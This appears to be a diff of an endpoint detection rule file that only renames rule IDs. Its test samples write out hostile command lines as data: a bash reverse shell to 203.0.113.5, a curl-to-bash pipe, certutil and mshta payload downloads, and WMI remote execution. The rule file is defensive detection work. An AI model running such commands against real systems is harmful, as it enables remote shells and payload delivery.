@@ -3,7 +3,7 @@ defaults:
   sources: [windows, linux]
   event: {category: process, action: process_start, outcome: success, host: ws-021, user: alice}
 rules:
-  - id: VGT-ENDP-001
+  - id: ORI-ENDP-001
     name: Suspicious PowerShell command line
     severity: high
     confidence: 70
@@ -23,7 +23,7 @@ rules:
         - [{process: powershell.exe, command_line: powershell -NoP -enc SQBFAFgA}]
       quiet:
         - [{process: powershell.exe, command_line: powershell Get-Service}]
-  - id: VGT-ENDP-002
+  - id: ORI-ENDP-002
     name: Office program started a command interpreter
     severity: high
     confidence: 85
@@ -44,7 +44,7 @@ rules:
       quiet:
         - [{parent_process: explorer.exe, process: cmd.exe}]
         - [{parent_process: winword.exe, process: splwow64.exe}]
-  - id: VGT-ENDP-003
+  - id: ORI-ENDP-003
     name: Download with certutil
     severity: high
     confidence: 85
@@ -60,7 +60,7 @@ rules:
         - [{process: certutil.exe, command_line: "certutil -urlcache -split -f http://203.0.113.5/a.exe"}]
       quiet:
         - [{process: certutil.exe, command_line: certutil -store my}]
-  - id: VGT-ENDP-004
+  - id: ORI-ENDP-004
     name: Script or DLL started from the internet by a Windows tool
     severity: high
     confidence: 85
@@ -76,7 +76,7 @@ rules:
         - [{process: mshta.exe, command_line: "mshta https://203.0.113.5/x.hta"}]
       quiet:
         - [{process: rundll32.exe, command_line: "rundll32 shell32.dll,Control_RunDLL"}]
-  - id: VGT-ENDP-005
+  - id: ORI-ENDP-005
     name: Download with bitsadmin or curl into a public folder
     severity: medium
     confidence: 65
@@ -97,7 +97,7 @@ rules:
         - [{process: curl.exe, command_line: 'curl http://203.0.113.5/a.exe -o C:\Users\Public\a.exe', raw: curl http 203.0.113.5}]
       quiet:
         - [{process: curl.exe, command_line: 'curl http://intranet/health', raw: curl http intranet}]
-  - id: VGT-ENDP-006
+  - id: ORI-ENDP-006
     name: Program started from a temporary or public folder
     severity: medium
     confidence: 50
@@ -114,7 +114,7 @@ rules:
         - [{source_type: windows, process: a.exe, process_path: 'C:\Users\Public\a.exe'}]
       quiet:
         - [{source_type: windows, process: word.exe, process_path: 'C:\Program Files\Office\word.exe'}]
-  - id: VGT-ENDP-007
+  - id: ORI-ENDP-007
     name: System program in the wrong folder
     severity: high
     confidence: 85
@@ -130,7 +130,7 @@ rules:
         - [{source_type: windows, process: svchost.exe, process_path: 'C:\ProgramData\svchost.exe'}]
       quiet:
         - [{source_type: windows, process: svchost.exe, process_path: 'C:\Windows\System32\svchost.exe'}]
-  - id: VGT-ENDP-008
+  - id: ORI-ENDP-008
     name: Remote code run through WMI
     severity: high
     confidence: 75
@@ -146,7 +146,7 @@ rules:
         - [{process: wmic.exe, command_line: 'wmic /node:srv1 process call create "cmd /c calc"'}]
       quiet:
         - [{process: wmic.exe, command_line: wmic cpu get name}]
-  - id: VGT-ENDP-009
+  - id: ORI-ENDP-009
     name: Shell started by the WMI provider
     severity: high
     confidence: 75
@@ -162,7 +162,7 @@ rules:
         - [{parent_process: wmiprvse.exe, process: cmd.exe}]
       quiet:
         - [{parent_process: wmiprvse.exe, process: wmiapsrv.exe}]
-  - id: VGT-ENDP-010
+  - id: ORI-ENDP-010
     name: Reverse shell on Linux
     severity: critical
     confidence: 90
@@ -178,7 +178,7 @@ rules:
         - [{source_type: linux, process: bash, command_line: "bash -i >& /dev/tcp/203.0.113.5/443 0>&1"}]
       quiet:
         - [{source_type: linux, process: bash, command_line: bash /opt/backup.sh}]
-  - id: VGT-ENDP-011
+  - id: ORI-ENDP-011
     name: Script piped from the internet into a shell
     severity: medium
     confidence: 60
@@ -194,7 +194,7 @@ rules:
         - [{source_type: linux, command_line: "sh -c curl -s http://203.0.113.5/i.sh | bash"}]
       quiet:
         - [{source_type: linux, command_line: "curl -s https://intranet/health"}]
-  - id: VGT-ENDP-012
+  - id: ORI-ENDP-012
     name: Web server process started a shell
     severity: critical
     confidence: 85
@@ -209,7 +209,7 @@ rules:
         - [{parent_process: w3wp.exe, process: cmd.exe}]
       quiet:
         - [{parent_process: w3wp.exe, process: csc.exe}]
-  - id: VGT-ENDP-013
+  - id: ORI-ENDP-013
     name: Code injected into another process
     severity: high
     confidence: 65
@@ -225,7 +225,7 @@ rules:
         - [{action: process_injected, process: a.exe, file_path: 'C:\Windows\explorer.exe'}]
       quiet:
         - [{action: process_injected, process: msmpeng.exe, file_path: 'C:\Windows\explorer.exe'}]
-  - id: VGT-ENDP-014
+  - id: ORI-ENDP-014
     name: DLL loaded from a folder that users can write to
     severity: high
     confidence: 65
@@ -243,7 +243,7 @@ rules:
       quiet:
         - [{action: image_loaded, process: onedrive.exe, file_path: 'C:\Users\alice\AppData\Local\x.dll', fields: {signed: "true"}}]
         - [{action: image_loaded, process: a.exe, file_path: 'C:\Program Files\a\x.dll', fields: {signed: "false"}}]
-  - id: VGT-ENDP-015
+  - id: ORI-ENDP-015
     name: System DLL loaded from outside the Windows folder
     severity: high
     confidence: 80
@@ -259,7 +259,7 @@ rules:
         - [{action: image_loaded, process: update.exe, file_path: 'D:\share\version.dll'}]
       quiet:
         - [{action: image_loaded, process: update.exe, file_path: 'C:\Windows\System32\version.dll'}]
-  - id: VGT-ENDP-016
+  - id: ORI-ENDP-016
     name: Remote administration tool started
     severity: medium
     confidence: 55
@@ -276,7 +276,7 @@ rules:
         - [{process: anydesk.exe}]
       quiet:
         - [{process: mstsc.exe}]
-  - id: VGT-ENDP-017
+  - id: ORI-ENDP-017
     name: Container started with full rights on the host
     severity: high
     confidence: 70
